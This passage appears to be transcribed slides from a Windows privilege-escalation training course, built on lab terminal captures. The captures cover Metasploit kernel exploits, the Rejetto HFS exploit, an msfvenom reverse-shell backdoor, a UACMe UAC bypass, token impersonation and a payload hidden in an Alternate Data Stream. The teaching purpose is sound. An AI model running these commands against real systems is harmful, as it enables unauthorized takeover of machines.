+===============
+
+   Id  Name         Type                 Information                    Connection
+   --  ----         ----                 -----------                    ----------
+   2   powershell   windows              Accountant @ WIN7-PC           10.10.10.10:4444 -> 10.10.10.7:49166 (10.10.10.7)
+   3   meterpreter  x64/windows          Win7-PC\Accountant @ WIN7-PC   10.10.10.10:4433 -> 10.10.10.7:49167 (10.10.10.7)
+
+msf6 post(multi/recon/local_exploit_suggester) > run
+
+[*] Collecting local exploits for x64/windows...
+[*] 31 exploit checks are being tried...
+[+] exploit/windows/local/bypassuac_dotnet_profiler: The target appears to be vulnerable.
+[+] exploit/windows/local/bypassuac_sdclt: The target appears to be vulnerable.
+[+] exploit/windows/local/cve_2019_1458_wizardopium: The target appears to be vulnerable.
+[+] exploit/windows/local/cve_2020_1054_drawiconex_lpe: The target appears to be vulnerable.
+[+] exploit/windows/local/ms10_092_schelevator: The target appears to be vulnerable.
+[+] exploit/windows/local/ms16_014_wmi_recv_notif: The target appears to be vulnerable.
+[+] exploit/windows/local/tokenmagic: The target appears to be vulnerable.
+[*] exploit/windows/local/virtual_box_opengl_escape: The service is running, but could not be validated.
+[*] Post module execution completed
+
+[2] (terminal — ms16_014_wmi_recv_notif exploit run, session 4 opened)
+
+msf6 exploit(windows/local/ms16_014_wmi_recv_notif) > set SESSION 3
+SESSION => 3
+msf6 exploit(windows/local/ms16_014_wmi_recv_notif) > sessions
+
+Active sessions
+===============
+
+   Id  Name         Type                 Information                    Connection
+   --  ----         ----                 -----------                    ----------
+   2   powershell   windows              Accountant @ WIN7-PC           10.10.10.10:4444 -> 10.10.10.7:49166 (10.10.10.7)
+   3   meterpreter  x64/windows          Win7-PC\Accountant @ WIN7-PC   10.10.10.10:4433 -> 10.10.10.7:49167 (10.10.10.7)
+
+msf6 exploit(windows/local/ms16_014_wmi_recv_notif) > set LPORT 4422
+LPORT => 4422
+msf6 exploit(windows/local/ms16_014_wmi_recv_notif) > exploit
+
+[*] Started reverse TCP handler on 10.10.10.10:4422
+[*] Reflectively injecting the exploit DLL and running it...
+[*] Launching netsh to host the DLL...
+[+] Process 3240 launched.
+[*] Reflectively injecting the DLL into 3240...
+[+] Exploit finished, wait for (hopefully privileged) payload execution to complete.
+[*] Sending stage (200262 bytes) to 10.10.10.7
+[*] Meterpreter session 4 opened (10.10.10.10:4422 -> 10.10.10.7:49183) at 2021-12-26 19:44:02 -0500
+
+meterpreter >
+
+
+PAGE 34
+======
+
+[1] (terminal — Windows-Exploit-Suggester run against the collected systeminfo)
+
+kali@kali:~/Desktop/Windows-Enum/Windows-Exploit-Suggester
+> $ ./windows-exploit-suggester.py --database 2021-12-26-mssb.xls --systeminfo ~/Desktop/win7.txt
+[*] initiating winsploit version 3.3...
+[*] database file detected as xls or xlsx based on extension
+[*] attempting to read from the systeminfo input file
+[+] systeminfo input file read successfully (ascii)
+[*] querying database file for potential vulnerabilities
+[*] comparing the 2 hotfix(es) against the 386 potential bulletins(s) with a database of 137 known exploits
+[*] there are now 386 remaining vulns
+[+] [E] exploitdb PoC, [M] Metasploit module, [*] missing bulletin
+[+] windows version identified as 'Windows 7 SP1 64-bit'
+
+[E] MS16-135: Security Update for Windows Kernel-Mode Drivers (3199135) - Important
+    https://www.exploit-db.com/exploits/40745/ -- Microsoft Windows Kernel - win32k Denial of Service (MS16-135)
+    https://www.exploit-db.com/exploits/41015/ -- Microsoft Windows Kernel - 'win32k.sys' 'NtSetWindowLongPtr' Privilege Escalation (MS16-135) (2)
+    https://github.com/tinysec/public/tree/master/CVE-2016-7255
+
+[E] MS16-098: Security Update for Windows Kernel-Mode Drivers (3178466) - Important
+    https://www.exploit-db.com/exploits/41020/ -- Microsoft Windows 8.1 (x64) - RGNOBJ Integer Overflow (MS16-098)
+
+[2] (browser — the MS16-135 exploit source in the SecWiki repository)
+
+https://github.com/SecWiki/windows-kernel-exploits/blob/master/MS16-135/41015.c
+
+Repository : SecWiki/windows-kernel-exploits  (master)
+File       : MS16-135 / 41015.c
+Commit     : dcae3b4 on Aug 1, 2017
+Size       : 820 lines (635 sloc) 23.6 KB
+
+// Source: https://ricklarabee.blogspot.com/2017/01/virtual-memory-page-tables-and-one-bit.html
+// Binary: https://github.com/rlarabee/exploits/raw/8b9eb646516d7f022a010f28018209f331c28975/cve-2016-7255/compiled/cve-2016-7255.exe
+
+// ricklarabee.blogspot.com
+// This program is free software; you can redistribute it and/or
+// modify it under the terms of the GNU General Public License
+// as published by the Free Software Foundation.
+
+Mirror: https://github.com/offensive-security/exploit-database-bin-sploits/raw/master/sploits/41015.exe
+
+
+PAGE 35
+======
+
+[1] (meterpreter — upload the exploit, open a shell and list the directory)
+
+meterpreter > cd Temp\\
+meterpreter > ls
+No entries exist in C:\Temp
+
+meterpreter > upload ~/Downloads/41015.exe
+[*] uploading  : /home/kali/Downloads/41015.exe -> 41015.exe
+[*] Uploaded 132.50 KiB of 132.50 KiB (100.0%): /home/kali/Downloads/41015.exe -> 41015.exe
+[*] uploaded   : /home/kali/Downloads/41015.exe -> 41015.exe
+
+meterpreter > shell
+Process 1848 created.
+Channel 15 created.
+Microsoft Windows [Version 6.1.7601]
+Copyright (c) 2009 Microsoft Corporation. All rights reserved.
+
+C:\Temp>dir
+Volume in drive C has no label.
+Volume Serial Number is 7C78-CC0D
+
+ Directory of C:\Temp
+
+12/27/2021  03:57 AM    <DIR>          .
+12/27/2021  03:57 AM    <DIR>          ..
+12/27/2021  03:57 AM           135,680 41015.exe
+               1 File(s)        135,680 bytes
+               2 Dir(s)  31,475,363,840 bytes free
+
+[2] (terminal — running the kernel exploit for Windows 7, then whoami)
+
+C:\Temp>.\41015.exe
+Please enter an OS version
+The following OS'es are supported:
+[+] 7  - Windows 7
+[+] 81 - Windows 8.1
+[+] 10 - Windows 10 prior to build release 14393 (Anniversary Update)
+[+] 12 - Windows 2012 R2
+
+[+] For example: cve-2016-7255.exe 7 -- for Windows 7
+
+C:\Temp>.\41015.exe 7
+Microsoft Windows [Version 6.1.7601]
+Copyright (c) 2009 Microsoft Corporation. All rights reserved.
+
+C:\Temp>whoami
+nt authority\system
+
+C:\Temp>
+
+
+PAGE 36
+======
+
+[1] UAC (USER ACCOUNT CONTROL)
+
+  • User Account Control (UAC) is a Windows security feature introduced in
+    Windows Vista that is used to prevent unauthorized changes from being made to
+    the operating system.
+
+  • UAC is used to ensure that changes to the operating system require approval
+    from the administrator or a user account that is part of the local
+    administrators group.
+
+  • A non-privileged user attempting to execute a program with elevated
+    privileges will be prompted with the UAC credential prompt, whereas a
+    privileged user will be prompted with a consent prompt.
+
+  • Attacks can bypass UAC in order to execute malicious executables with
+    elevated privileges.
+
+  (screenshot on the slide: the Windows UAC consent prompt)
+
+    User Account Control
+    Do you want to allow this app to make changes to your device?
+
+    Windows Command Processor
+
+    Verified publisher: Microsoft Windows
+
+    Show more details
+
+[2] BYPASSING UAC
+
+  • In order to successfully bypass UAC, we will need to have access to a user
+    account that is a part of the local administrators group on the Windows
+    target system.
+
+  • UAC allows a program to be executed with administrative privileges,
+    consequently prompting the user for confirmation.
+
+  • UAC has various integrity levels ranging from low to high, if the UAC
+    protection level is set below high, Windows programs can be executed with
+    elevated privileges without prompting the user for confirmation.
+
+  • There are multiple tools and techniques that can be used to bypass UAC,
+    however, the tool and technique used will depend on the version of Windows
+    running on the target system.
+
+
+PAGE 37
+======
+
+[1] BYPASSING UAC WITH UACME
+
+  • UACMe is an open source, robust privilege escalation tool developed by
+    @hfire0x. It can be used to bypass Windows UAC by leveraging various
+    techniques.
+
+      - GitHub: https://github.com/hfiref0x/UACME
+
+  • The UACME GitHub repository contains a very well documented list of methods
+    that can be used to bypass UAC on multiple versions of Windows ranging from
+    Windows 7 to Windows 10.
+
+  • It allows attackers to execute malicious payloads on a Windows target with
+    administrative/elevated privileges by abusing the inbuilt Windows
+    AutoElevate tool.
+
+  • The UACMe GitHub repository has more than 60 exploits that can be used to
+    bypass UAC depending on the version of Windows running on the target.
+
+[2] (command prompt — local users and members of the administrators group)
+
+Microsoft Windows [Version 10.0.17763.379]
+(c) 2018 Microsoft Corporation. All rights reserved.
+
+C:\Users\IEUser>net users
+
+User accounts for \\MSEDGEWIN10
+
+-------------------------------------------------------------------------------
+Administrator            DefaultAccount           empire
+Guest                    IEUser                   sshd
+WDAGUtilityAccount
+The command completed successfully.
+
+C:\Users\IEUser>net localgroup administrators
+Alias name     administrators
+Comment        Administrators have complete and unrestricted access to the computer/domain
+
+Members
+-------------------------------------------------------------------------------
+Administrator
+IEUser
+The command completed successfully.
+
+C:\Users\IEUser>
+
+
+PAGE 38
+======
+
+[1] (terminal — port scan of the HFS target)
+
+root@attackdefense:~# nmap 10.2.22.220
+Starting Nmap 7.91 ( https://nmap.org ) at 2021-12-28 07:18 IST
+Nmap scan report for 10.2.22.220
+Host is up (0.0035s latency).
+Not shown: 989 closed ports
+PORT      STATE SERVICE
+80/tcp    open  http
+135/tcp   open  msrpc
+139/tcp   open  netbios-ssn
+445/tcp   open  microsoft-ds
+3389/tcp  open  ms-wbt-server
+49152/tcp open  unknown
+49153/tcp open  unknown
+49154/tcp open  unknown
+49155/tcp open  unknown
+49163/tcp open  unknown
+49165/tcp open  unknown
+
+Nmap done: 1 IP address (1 host up) scanned in 1.45 seconds
+root@attackdefense:~#
+
+[2] (terminal — msf started, global RHOSTS set, Rejetto module searched and selected)
+
+       =[ metasploit v6.0.21-dev                          ]
++ -- --=[ 2087 exploits - 1126 auxiliary - 354 post       ]
++ -- --=[ 596 payloads - 45 encoders - 10 nops            ]
++ -- --=[ 7 evasion                                       ]
+
+Metasploit tip: Use sessions -1 to interact with the last opened session
+
+msf6 > setg RHOSTS 10.2.22.220
+RHOSTS => 10.2.22.220
+msf6 > search rejetto
+
+Matching Modules
+================
+
+   #  Name                                    Disclosure Date  Rank       Check  Description
+   -  ----                                    ---------------  ----       -----  -----------
+   0  exploit/windows/http/rejetto_hfs_exec   2014-09-11       excellent  Yes    Rejetto HttpFileServer Remote Command Execution
+
+Interact with a module by name or index. For example info 0, use 0 or use exploit/windows/http/rejetto_hfs_exec
+
+msf6 > use exploit/windows/http/rejetto_hfs_exec
+
+
+PAGE 39
+======
+
+[1] (terminal — Rejetto HFS exploit run, meterpreter session opened)
+
+        Name      Current Setting  Required  Description
+        ----      ---------------  --------  -----------
+        EXITFUNC  process          yes       Exit technique (Accepted: '', seh, thread, process, none)
+        LHOST     10.10.5.2         yes       The listen address (an interface may be specified)
+        LPORT     4444             yes       The listen port
+
+Exploit target:
+
+        Id  Name
+        --  ----
+        0   Automatic
+
+msf6 exploit(windows/http/rejetto_hfs_exec) > exploit
+
+[*] Started reverse TCP handler on 10.10.5.2:4444
+[*] Using URL: http://0.0.0.0:8080/n5UYkL7RL80w
+[*] Local IP: http://10.10.5.2:8080/n5UYkL7RL80w
+[*] Server started.
+[*] Sending a malicious request to /
+/usr/share/metasploit-framework/modules/exploits/windows/http/rejetto_hfs_exec.rb:110: warning: URI.escape is obsolete
+/usr/share/metasploit-framework/modules/exploits/windows/http/rejetto_hfs_exec.rb:110: warning: URI.escape is obsolete
+[*] Payload request received: /n5UYkL7RL80w
+[*] Sending stage (175174 bytes) to 10.2.22.220
+[*] Meterpreter session 1 opened (10.10.5.2:4444 -> 10.2.22.220:49192) at 2021-12-28 07:21:24 +0530
+[!] Tried to delete %TEMP%\mWCSOLGgMJhdjz.vbs, unknown result
+[*] Server stopped.
+
+meterpreter >
+
+[2] (meterpreter — sysinfo, migrate into explorer.exe, sysinfo again)
+
+meterpreter > sysinfo
+Computer        : VICTIM
+OS              : Windows 2012 R2 (6.3 Build 9600).
+Architecture    : x64
+System Language : en_US
+Domain          : WORKGROUP
+Logged On Users : 2
+Meterpreter     : x86/windows
+meterpreter > pgrep explorer
+2448
+meterpreter > migrate 2448
+[*] Migrating from 820 to 2448...
+[*] Migration completed successfully.
+meterpreter > sysinfo
+Computer        : VICTIM
+OS              : Windows 2012 R2 (6.3 Build 9600).
+Architecture    : x64
+System Language : en_US
+Domain          : WORKGROUP
+Logged On Users : 2
+Meterpreter     : x64/windows
+meterpreter > getuid
+Server username: VICTIM\admin
+
+
+PAGE 40
+======
+
+[1] (meterpreter — enabled privileges, then a shell and the local user list)
+
+meterpreter > getprivs
+
+Enabled Process Privileges
+==========================
+
+Name
+----
+SeChangeNotifyPrivilege
+SeIncreaseWorkingSetPrivilege
+SeShutdownPrivilege
+SeTimeZonePrivilege
+SeUndockPrivilege
+
+meterpreter > shell
+Process 1048 created.
+Channel 1 created.
+Microsoft Windows [Version 6.3.9600]
+(c) 2013 Microsoft Corporation. All rights reserved.
+
+C:\Windows\system32>net user
+
+User accounts for \\VICTIM
+
+-------------------------------------------------------------------------------
+admin                    Administrator            Guest
+The command completed successfully.
+
+C:\Windows\system32>
+
+[2] (command prompt — attempt to change the admin password is denied)
+
+C:\Windows\system32>net user admin password123
+System error 5 has occurred.
+
+Access is denied.
+
+
+PAGE 41
+======
+
+[1] (browser — the UACME repository page)
+
+https://github.com/hfiref0x/UACME
+
+Repository  : hfiref0x / UACME (Public)
+Description : Defeating Windows User Account Control
+Topics      : uac, uac-bypass, bypass-uac
+Latest tag  : v3.5.8
+Files shown : .gitattributes, LICENSE.md, README.md, UACME.sha256, appveyor.yml, Source
+Requirements: Defeating Windows User Account Control by abusing built-in Windows
+              AutoElevate backdoor.
+Binaries    : https://github.com/hfiref0x/UACME/tree/master/Bin
+
+[2] (terminal — msfvenom builds the backdoor executable)
+
+root@attackdefense:~# msfvenom -p windows/meterpreter/reverse_tcp LHOST=10.10.5.2 LPORT=1234 -f exe > backdoor.exe
+[-] No platform was selected, choosing Msf::Module::Platform::Windows from the payload
+[-] No arch selected, selecting arch: x86 from the payload
+No encoder specified, outputting raw payload
+Payload size: 354 bytes
+Final size of exe file: 73802 bytes
+
+root@attackdefense:~# ls
+Desktop  backdoor.exe  thinclient_drives
+
+root@attackdefense:~# msfconsole
+
+[3] (terminal — multi/handler configured for the backdoor)
+
+msf6 > use multi/handler
+Using configured payload generic/shell_reverse_tcp
+msf6 exploit(multi/handler) > set payload windows/meterpreter/reverse_tcp
+payload => windows/meterpreter/reverse_tcp
+msf6 exploit(multi/handler) > set LHOST 10.10.5.2
+LHOST => 10.10.5.2
+msf6 exploit(multi/handler) > set LPORT 1234
+LPORT => 1234
+msf6 exploit(multi/handler) > run
+
+[*] Started reverse TCP handler on 10.10.5.2:1234
+
+
+PAGE 42
+======
+
+[1] (meterpreter — backdoor and UACMe uploaded to C:\Temp, then a shell)
+
+meterpreter > cd C:\\
+meterpreter > mkdir Temp
+Creating directory: Temp
+meterpreter > cd Temp
+meterpreter > upload backdoor.exe
+[*] uploading  : /root/backdoor.exe -> backdoor.exe
+[*] Uploaded 72.07 KiB of 72.07 KiB (100.0%): /root/backdoor.exe -> backdoor.exe
+[*] uploaded   : /root/backdoor.exe -> backdoor.exe
+meterpreter > upload /root/Desktop/tools/UACME/Akagi64.exe
+[*] uploading  : /root/Desktop/tools/UACME/Akagi64.exe -> Akagi64.exe
+[*] Uploaded 194.50 KiB of 194.50 KiB (100.0%): /root/Desktop/tools/UACME/Akagi64.exe -> Akagi64.exe
+[*] uploaded   : /root/Desktop/tools/UACME/Akagi64.exe -> Akagi64.exe
+
+meterpreter > shell
+Process 2124 created.
+Channel 4 created.
+Microsoft Windows [Version 6.3.9600]
+(c) 2013 Microsoft Corporation. All rights reserved.
+
+[2] (command prompt — UAC bypass via UACMe method 23)
+
+C:\Temp>.\Akagi64.exe 23 C:\Temp\backdoor.exe
+
+[3] (meterpreter — privileges after the UAC bypass; the frame starts in the middle
+    of the list)
+
+SeBackupPrivilege
+SeChangeNotifyPrivilege
+SeCreateGlobalPrivilege
+SeCreatePagefilePrivilege
+SeCreateSymbolicLinkPrivilege
+SeDebugPrivilege
+SeImpersonatePrivilege
+SeIncreaseBasePriorityPrivilege
+SeIncreaseQuotaPrivilege
+SeIncreaseWorkingSetPrivilege
+SeLoadDriverPrivilege
+SeManageVolumePrivilege
+SeProfileSingleProcessPrivilege
+SeRemoteShutdownPrivilege
+SeRestorePrivilege
+SeSecurityPrivilege
+SeShutdownPrivilege
+SeSystemEnvironmentPrivilege
+SeSystemProfilePrivilege
+SeSystemtimePrivilege
+SeTakeOwnershipPrivilege
+SeTimeZonePrivilege
+SeUndockPrivilege
+
+meterpreter > ps
+
+
+PAGE 43
+======
+
+[1] (meterpreter — process list tail, then migrate into a SYSTEM process)
+
+    PID    PPID  Name            Arch  Session  User                          Path
+    ---    ----  ----            ----  -------  ----                          ----
+    1540   820   cmd.exe         x86   1        VICTIM\admin                  C:\Windows\SysWOW64\cmd.exe
+    1632   680   svchost.exe     x64   0        NT AUTHORITY\NETWORK SERVICE  C:\Windows\System32\svchost.exe
+    1688   680   svchost.exe     x64   0        NT AUTHORITY\NETWORK SERVICE  C:\Windows\System32\svchost.exe
+    1952   2308  PkgMgr.exe      x64   1        VICTIM\admin                  C:\Windows\System32\PkgMgr.exe
+    2012   680   msdtc.exe       x64   0        NT AUTHORITY\NETWORK SERVICE  C:\Windows\System32\msdtc.exe
+    2076   1540  conhost.exe     x64   1        VICTIM\admin                  C:\Windows\System32\conhost.exe
+    2124   2448  cmd.exe         x64   1        VICTIM\admin                  C:\Windows\System32\cmd.exe
+    2184   748   WmiPrvSE.exe    x64   0        NT AUTHORITY\SYSTEM           C:\Windows\System32\wbem\WmiPrvSE.exe
+    2308   2124  Akagi64.exe     x64   1        VICTIM\admin                  C:\Temp\Akagi64.exe
+    2364   912   taskhostex.exe  x64   1        VICTIM\admin                  C:\Windows\System32\taskhostex.exe
+    2396   856   backdoor.exe    x86   1        VICTIM\admin                  C:\Temp\backdoor.exe
+    2448   2436  explorer.exe    x64   1        VICTIM\admin                  C:\Windows\explorer.exe
+    2852   2448  hfs.exe         x86   1        VICTIM\admin                  C:\Users\admin\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\hfs.exe
+
+meterpreter > migrate 688
+[*] Migrating from 2396 to 688...
+[*] Migration completed successfully.
+meterpreter > sysinfo
+Computer        : VICTIM
+OS              : Windows 2012 R2 (6.3 Build 9600).
+Architecture    : x64
+System Language : en_US
+Domain          : WORKGROUP
+Logged On Users : 2
+Meterpreter     : x64/windows
+
+meterpreter > getuid
+Server username: NT AUTHORITY\SYSTEM
+
+[2] WINDOWS ACCESS TOKENS
+
+Windows access tokens are a core element of the authentication process on Windows
+and are created and managed by the Local Security Authority Subsystem Service
+(LSASS).
+
+A Windows access token is responsible for identifying and describing the security
+context of a process or thread running on a system. Simply put, an access token
+can be thought of as a temporary key akin to a web cookie that provides users with
+access to a system or network resource without having to provide credentials each
+time a process is started or a system resource is accessed.
+
+Access tokens are generated by the winlogon.exe process every time a user
+authenticates successfully and includes the identity and privileges of the user
+account associated with the thread or process. This token is then attached to the
+userinit.exe process, after which all child processes started by a user will
+inherit a copy of the access token from their creator and will run under the
+privileges of the same access token.
+
+
+PAGE 44
+======
+
+[1] WINDOWS ACCESS TOKENS
+
+Windows access tokens are categorized based on the varying security levels
+assigned to them. These security levels are used to determine the privileges that
+are assigned to a specific token.
+
+An access token will typically be assigned one of the following security levels:
+
+  • Impersonate-level tokens are created as a direct result of a non-interactive
+    login on Windows, typically through specific system services or domain
+    logons.
+
+  • Delegate-level tokens are typically created through an interactive login on
+    Windows, primarily through a traditional login or through remote access
+    protocols such as RDP.
+
+  • Impersonate-level tokens can be used to impersonate a token on the local
+    system and not on any external systems that utilize the token.
+
+  • Delegate-level tokens pose the largest threat as they can be used to
+    impersonate tokens on any system.
+
+[2] WINDOWS PRIVILEGES
+
+  • The process of impersonating access tokens to elevate privileges on a system
+    will primarily depend on the privileges assigned to the account that has been
+    exploited to gain initial access as well as the impersonation or delegation
+    tokens available.
+
+  • The following are the privileges that are required for a successful
+    impersonation attack:
+
+      - SeAssignPrimaryToken: This allows a user to impersonate tokens.
+      - SeCreateToken: This allows a user to create an arbitrary token with
+        administrative privileges.
+      - SeImpersonatePrivilege: This allows a user to create a process under the
+        security context of another user typically with administrative
+        privileges.
+
+
+PAGE 45
+======
+
+[1] THE INCOGNITO MODULE
+
+  • Incognito is a built-in meterpreter module that was originally a standalone
+    application that allows you to impersonate user tokens after successful
+    exploitation.
+
+  • We can use the incognito module to display a list of available tokens that we
+    can impersonate.
+
+[2] (terminal — HFS target rescanned, then msfconsole started)
+
+root@attackdefense:~# nmap 10.2.24.20
+Starting Nmap 7.91 ( https://nmap.org ) at 2021-12-29 03:32 IST
+Nmap scan report for 10.2.24.20
+Host is up (0.0028s latency).
+Not shown: 995 closed ports
+PORT     STATE SERVICE
+80/tcp   open  http
+135/tcp  open  msrpc
+139/tcp  open  netbios-ssn
+445/tcp  open  microsoft-ds
+3389/tcp  open  ms-wbt-server
+
+Nmap done: 1 IP address (1 host up) scanned in 2.66 seconds
+root@attackdefense:~# service postgresql start && msfconsole
+Starting PostgreSQL 13 database server: main.
+
+
+PAGE 46
+======
+
+[1] (terminal — rejetto_hfs_exec against 10.2.24.20; the frame starts in the
+    middle of the options table)
+
+        TARGETURI  /     yes  The path of the web application
+        URIPATH          no   The URI to use for this exploit (default is random)
+        VHOST            no   HTTP server virtual host
+
+Payload options (windows/meterpreter/reverse_tcp):
+
+        Name      Current Setting  Required  Description
+        ----      ---------------  --------  -----------
+        EXITFUNC  process          yes       Exit technique (Accepted: '', seh, thread, process, none)
+        LHOST     10.10.5.2         yes       The listen address (an interface may be specified)
+        LPORT     4444             yes       The listen port
+
+Exploit target:
+
+        Id  Name
+        --  ----
+        0   Automatic
+
+msf6 exploit(windows/http/rejetto_hfs_exec) > set RHOSTS 10.2.24.20
+RHOSTS => 10.2.24.20
+msf6 exploit(windows/http/rejetto_hfs_exec) > exploit
+
+[*] Started reverse TCP handler on 10.10.5.2:4444
+[*] Using URL: http://0.0.0.0:8080/SmUg4kavFpHJI8g
+[*] Local IP: http://10.10.5.2:8080/SmUg4kavFpHJI8g
+[*] Server started.
+[*] Sending a malicious request to /
+[*] Payload request received: /SmUg4kavFpHJI8g
+[*] Sending stage (175174 bytes) to 10.2.24.20
+
+
+PAGE 47
+======
+
+[1] (meterpreter — low-privilege session: migration denied, LOCAL SERVICE, PrivEsc
+    privileges present)
+
+meterpreter > sysinfo
+Computer        : ATTACKDEFENSE
+OS              : Windows 2016+ (10.0 Build 17763).
+Architecture    : x64
+System Language : en_US
+Meterpreter     : x86/windows
+meterpreter > pgrep explorer
+3512
+meterpreter > migrate 3512
+[*] Migrating from 4676 to 3512...
+[-] core_migrate: Operation failed: Access is denied.
+meterpreter > getuid
+Server username: NT AUTHORITY\LOCAL SERVICE
+meterpreter > getprivs
+
+Enabled Process Privileges
+==========================
+
+Name
+----
+SeAssignPrimaryTokenPrivilege
+SeAuditPrivilege
+SeChangeNotifyPrivilege
+SeCreateGlobalPrivilege
+SeImpersonatePrivilege
+SeIncreaseQuotaPrivilege
+SeIncreaseWorkingSetPrivilege
+SeSystemtimePrivilege
+SeTimeZonePrivilege
+
+meterpreter >
+
+[2] (meterpreter — incognito extension loaded)
+
+meterpreter > load incognito
+Loading extension incognito...Success.
+
+
+PAGE 48
+======
+
+[1] (meterpreter — available tokens listed, Administrator impersonated)
+
+meterpreter > list_tokens -u
+[-] Warning: Not currently running as SYSTEM, not all tokens will be available
+    Call rev2self if primary process token is SYSTEM
+
+Delegation Tokens Available
+========================================
+ATTACKDEFENSE\Administrator
+NT AUTHORITY\LOCAL SERVICE
+
+Impersonation Tokens Available
+========================================
+No tokens available
+
+meterpreter > impersonate_token "ATTACKDEFENSE\Administrator"
+[-] Warning: Not currently running as SYSTEM, not all tokens will be available
+    Call rev2self if primary process token is SYSTEM
+[+] Delegation token available
+[+] Successfully impersonated user ATTACKDEFENSE\Administrator
+
+meterpreter > getuid
+Server username: ATTACKDEFENSE\Administrator
+
+meterpreter > getprivs
+[-] stdapi_sys_config_getprivs: Operation failed: Access is denied.
+
+meterpreter > pgrep explorer
+3512
+meterpreter > migrate 2512
+[*] Migrating from 2164 to 2512...
+[-] Error running command migrate: Rex::RuntimeError Cannot migrate into non existent process
+meterpreter > migrate 3512
+[*] Migrating from 2164 to 3512...
+[*] Migration completed successfully.
+
+meterpreter > getprivs
+
+[2] (meterpreter — full privilege set of the impersonated Administrator)
+
+Enabled Process Privileges
+==========================
+
+Name
+----
+SeBackupPrivilege
+SeChangeNotifyPrivilege
+SeCreateGlobalPrivilege
+SeCreatePagefilePrivilege
+SeCreateSymbolicLinkPrivilege
+SeDebugPrivilege
+SeImpersonatePrivilege
+SeIncreaseBasePriorityPrivilege
+SeIncreaseQuotaPrivilege
+SeIncreaseWorkingSetPrivilege
+SeLoadDriverPrivilege
+SeManageVolumePrivilege
+SeProfileSingleProcessPrivilege
+SeRemoteShutdownPrivilege
+SeRestorePrivilege
+SeSecurityPrivilege
+SeShutdownPrivilege
+SeSystemEnvironmentPrivilege
+SeSystemProfilePrivilege
+SeSystemtimePrivilege
+SeTakeOwnershipPrivilege
+SeTimeZonePrivilege
+SeUndockPrivilege
+
+meterpreter > getuid
+Server username: ATTACKDEFENSE\Administrator
+
+meterpreter >
+
+
+PAGE 49
+======
+
+[1] ALTERNATE DATA STREAMS (ADS)
+
+  • Alternate Data Streams (ADS) is an NTFS (New Technology File System) file
+    attribute and was designed to provide compatibility with the MacOS HFS
+    (Hierarchical File System).
+
+  • Any file created on an NTFS formatted drive will have two different
+    forks/streams:
+
+      - Data stream - Default stream that contains the data of the file.
+      - Resource stream - Typically contains the metadata of the file.
+
+  • Attackers can use ADS to hide malicious code or executables in legitimate
+    files in order to evade detection.
+
+  • This can be done by storing the malicious code or executables in the file
+    attribute resource stream (metadata) of a legitimate file.
+
+  • This technique is usually used to evade basic signature based AVs and static
+    scanning tools.
+
+
+PAGE 50
+======
+
+[1] (command prompt on Windows 7 — a text file is created and its properties opened)
+
+Microsoft Windows [Version 6.1.7601]
+Copyright (c) 2009 Microsoft Corporation. All rights reserved.
+
+C:\Users\Win7>cd Desktop
+C:\Users\Win7\Desktop>notepad test.txt
+C:\Users\Win7\Desktop>
+
+    test Properties
+    General | Security | Details | Previous Versions
+      Property            Value
+      File
+      Name                test.txt
+      Type                Text Document
+      Folder path         C:\Users\Win7\Desktop
+      Size                12 bytes
+      Date created        12/29/2021 3:30 AM
+      Date modified       12/29/2021 3:30 AM
+      Attributes          A
+      Owner               Win7-PC\Win7
+      Computer            WIN7-PC (this computer)
+      Remove Properties and Personal Information
+
+
+PAGE 51
+======
+
+[1] (command prompt — hiding a stream inside the file and confirming it is not
+    listed by dir)
+
+C:\Users\Win7>cd Desktop
+C:\Users\Win7\Desktop>notepad test.txt
+C:\Users\Win7\Desktop>rm test.txt
+'rm' is not recognized as an internal or external command,
+operable program or batch file.
+C:\Users\Win7\Desktop>del test.txt
+C:\Users\Win7\Desktop>notepad test.txt:secret.txt
+C:\Users\Win7\Desktop>dir
+ Volume in drive C has no label.
+ Volume Serial Number is 7C78-CC0D
+
+ Directory of C:\Users\Win7\Desktop
+
+12/29/2021  03:32 AM    <DIR>          .
+12/29/2021  03:32 AM    <DIR>          ..
+12/29/2021  03:32 AM                 0 test.txt
+05/24/2021  01:49 AM         1,678,336 winPEASx64.exe
+               2 File(s)      1,678,336 bytes
+               2 Dir(s)  30,753,972,224 bytes free
+
+C:\Users\Win7\Desktop>notepad test.txt
+C:\Users\Win7\Desktop>
+
+
+PAGE 52
+======
+
+[1] (command prompt — payload hidden in an ADS of a log file, then executed)
+
+05/24/2021  01:49 AM         1,678,336 payload.exe
+               1 File(s)      1,678,336 bytes
+               2 Dir(s)  30,753,972,224 bytes free
+
+C:\Temp>type payload.exe > windowslog.txt:winpeas.exe
+C:\Temp>notepad windowslog.txt
+C:\Temp>dir
+ Volume in drive C has no label.
+ Volume Serial Number is 7C78-CC0D
+
+ Directory of C:\Temp
+
+12/29/2021  03:35 AM    <DIR>          .
+12/29/2021  03:35 AM    <DIR>          ..
+05/24/2021  01:49 AM         1,678,336 payload.exe
+12/29/2021  03:36 AM                15 windowslog.txt
+               2 File(s)      1,678,351 bytes
+               2 Dir(s)  30,752,292,864 bytes free
+
+C:\Temp>start windowslog.txt:winpeas.exe
+Access is denied.
+
+C:\Temp>cd \
+C:\>cd Windows\System32
+C:\Windows\System32>mklink wupdate.exe C:\Temp\windowslog.txt:winpeas.exe
+You do not have sufficient privilege to perform this operation.
+
+C:\Windows\System32>
+
+
+PAGE 53
+======
+
+[1] WINDOWS PASSWORD HASHES
+
+The Windows OS stores hashed user account passwords locally in the SAM (Security
+Accounts Manager) database.
+
+Hashing is the process of converting a piece of data into another value. A hashing
+function or algorithm is used to generate the new value. The result of a hashing
+algorithm is known as a hash or hash value.
+
+Authentication and verification of user credentials is facilitated by the Local
+Security Authority (LSA).
+
+Windows versions up to Windows Server 2003 utilize two different types of hashes:
+
+  • LM
+  • NTLM
+
+Windows disables LM hashing and utilizes NTLM hashing from Windows Vista onwards.
+
+[2] SAM DATABASE
+
+  • SAM (Security Account Manager) is a database file that is responsible for
+    managing user accounts and passwords on Windows. All user account passwords
+    stored in the SAM database are hashed.
+
+  • The SAM database file cannot be copied while the operating system is running.
+
+  • The Windows NT kernel keeps the SAM database file locked and as a result,
+    attackers typically utilize in-memory techniques and tools to dump SAM hashes
+    from the LSASS process.
+
+  • In modern versions of Windows, the SAM database is encrypted with a syskey.
+
+Note: Elevated/Administrative privileges are required in order to access and
+interact with the LSASS process.
+
+
+PAGE 54
+======
+
+[1] LM (LANMAN)
+
+  • LM is the default hashing algorithm that was implemented in Windows operating
+    systems prior to NT4.0.
+
+  • The protocol is used to hash user passwords, and the hashing process can be
+    broken down into the following steps:
+
